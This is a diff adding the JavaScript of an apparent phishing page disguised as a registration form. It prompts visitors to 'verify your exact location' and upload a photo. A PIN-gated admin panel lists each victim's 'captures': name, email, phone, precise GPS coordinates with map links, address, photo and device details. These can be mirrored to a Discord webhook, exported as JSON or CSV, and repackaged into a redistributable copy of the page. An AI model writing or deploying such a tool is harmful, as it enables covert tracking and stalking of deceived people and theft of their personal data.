+  btn.disabled = false; btn.textContent = 'Complete registration';
+  window.scrollTo(0, 0);
+});
+const row = (k, v) => '<div class="dlrow"><span>' + k + '</span><b>' + esc(v) + '</b></div>';
+const esc = s => String(s).replace(/[&<>"]/g, c => ({ '&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;' }[c]));
+
+function resetAll(){
+  coords = null; photoData = '';
+  $('#regForm').reset();
+  $('#fAge').checked = true;
+  $('#pbox').classList.remove('has');
+  $('#ptxtTop').textContent = 'Upload photo';
+  $('#geoTxt').textContent = 'Tap to verify your exact location';
+  $('#geoBtn').className = 'geo';
+  $('#mapWrap').style.display = 'none';
+  $('#regMsg').className = 'msg';
+  go('reg');
+  window.scrollTo(0, 0);
+  setTimeout(() => verifyLocation(true), 600);
+}
+
+/* ---------- admin ---------- */
+$('#loginForm').addEventListener('submit', e => {
+  e.preventDefault();
+  if ($('#fPin').value.trim() === CONFIG.pin){
+    sessionStorage.setItem('mo_auth', '1');
+    $('#fPin').value = '';
+    go('admin');
+  } else {
+    $('#loginMsg').textContent = 'Wrong PIN.';
+    $('#loginMsg').className = 'msg show err';
+  }
+});
+function logout(){ sessionStorage.removeItem('mo_auth'); go('login'); }
+
+function renderCaps(){
+  $('#sTotal').textContent = caps.length;
+  $('#sGeo').textContent   = caps.filter(c => c.lat).length;
+  $('#sPhoto').textContent = caps.filter(c => c.photo).length;
+  if (!caps.length){
+    $('#capList').innerHTML = '<div class="empty">No captures yet.<br>Register once to test the flow.</div>';
+    return;
+  }
+  $('#capList').innerHTML = caps.map(c =>
+    '<div class="cap"><div class="hd">' +
+      (c.photo ? '<img src="' + c.photo + '" alt="">' : '<img alt="">') +
+      '<div><div class="n">' + esc(c.name) + '</div>' +
+      '<div class="m">' + new Date(c.ts).toLocaleString() + (c.localOnly ? ' · local only' : ' · sent') + '</div></div>' +
+    '</div><div class="kv">' +
+      '<div><b>City</b>' + esc(c.city) + '</div>' +
+      '<div><b>Email</b>' + esc(c.email) + '</div>' +
+      '<div><b>Phone</b>' + esc(c.phone) + '</div>' +
+      '<div><b>GPS</b>' + (c.lat ? c.lat + ', ' + c.lng + ' (±' + c.acc + 'm)' : 'n/a') + '</div>' +
+      (c.address ? '<div><b>Addr</b>' + esc(c.address) + '</div>' : '') +
+      (c.lat ? '<div><b>Map</b><a target="_blank" rel="noopener" href="https://maps.google.com/?q=' + c.lat + ',' + c.lng + '">open</a></div>' : '') +
+      '<div><b>Device</b>' + esc((c.ua || '').slice(0, 90)) + '</div>' +
+    '</div></div>'
+  ).join('');
+}
+
+function saveSettings(){
+  CONFIG.webhook = $('#fHook').value.trim();
+  const p = $('#fNewPin').value.trim();
+  if (p) CONFIG.pin = p;
+  localStorage.setItem('mo_hook', CONFIG.webhook);
+  localStorage.setItem('mo_pin', CONFIG.pin);
+  $('#hookState').textContent = CONFIG.webhook ? 'Webhook active — hits are mirrored to Discord.' : 'No webhook set. Captures stay in this browser + the server terminal.';
+  $('#fNewPin').value = CONFIG.pin;
+}
+
+function exportJSON(){
+  dl(new Blob([JSON.stringify(caps, null, 2)], { type: 'application/json' }), 'captures.json');
+}
+function exportCSV(){
+  const head = ['time','name','city','email','phone','lat','lng','acc','address','ua'];
+  const lines = [head.join(',')].concat(caps.map(c => head.map(k => '"' + String(c[k === 'time' ? 'ts' : k] ?? '').replace(/"/g, '""') + '"').join(',')));
+  dl(new Blob([lines.join('\n')], { type: 'text/csv' }), 'captures.csv');
+}
+function dl(blob, name){
+  const a = document.createElement('a');
+  a.href = URL.createObjectURL(blob); a.download = name;
+  a.click(); setTimeout(() => URL.revokeObjectURL(a.href), 4000);
+}
+function clearAll(){
+  if (!confirm('Delete all captures from this browser?')) return;
+  caps = []; persist(); renderCaps();
+}
+
+function dlFile(name, kind){
+  let text, type = 'text/plain';
+  if (kind === 'page'){
+    text = SELF_SRC
+      .replace(/webhook:\s*"[^"]*"/, 'webhook: ' + JSON.stringify(CONFIG.webhook))
+      .replace(/pin:\s*"[^"]*"/, 'pin: ' + JSON.stringify(CONFIG.pin));
+    type = 'text/html';
+  } else if (kind === 'py'){ text = $('#srcPY').textContent; }
+  else if (kind === 'sh'){ text = $('#srcSH').textContent; }
+  else { text = JSON.stringify(caps, null, 2); type = 'application/json'; }
+  dl(new Blob([text], { type: type + ';charset=utf-8' }), name);
+}
+
+/* ---------- boot ---------- */
+load();
+if (location.hash === '#admin') sessionStorage.getItem('mo_auth') ? go('admin') : go('login');
+</script>
+</body>
+</html>
